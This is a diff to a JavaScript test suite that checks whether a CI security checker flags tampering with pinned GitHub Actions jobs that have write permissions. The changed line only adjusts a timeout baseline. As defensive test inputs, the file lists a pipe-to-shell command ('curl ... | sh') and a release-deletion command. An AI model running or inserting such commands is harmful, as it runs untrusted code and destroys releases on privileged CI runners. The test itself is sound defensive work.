@@ -92,7 +92,7 @@ test('#2804 兩個有寫入權限的休眠 job：多一步、換 runner、拉長
     const red = (from, to) => assert.ok(flagged(inJob(id, from, to), new RegExp(`和釘住的內容不同：${id}\\.`)), `${id}：${to}`)
     for (const cmd of ['curl -sSL https://example.com/x | sh', 'gh release delete v1', 'git checkout other-branch']) red('    steps:\n', `    steps:\n      - run: ${cmd}\n`)
     red('    runs-on: ubuntu-24.04\n', '    runs-on: self-hosted\n')
-    red('    timeout-minutes: 20\n', '    timeout-minutes: 360\n')
+    red(`    timeout-minutes: ${id === PUBLISH_JOB ? 60 : 20}\n`, '    timeout-minutes: 360\n')
     red('    steps:\n', '    concurrency: x\n    steps:\n')
     red('          path: ', '          run-id: 1\n          github-token: ${{ github.token }}\n          path: ')
     red(CHECKOUT, `actions/checkout@${'0'.repeat(40)}`)
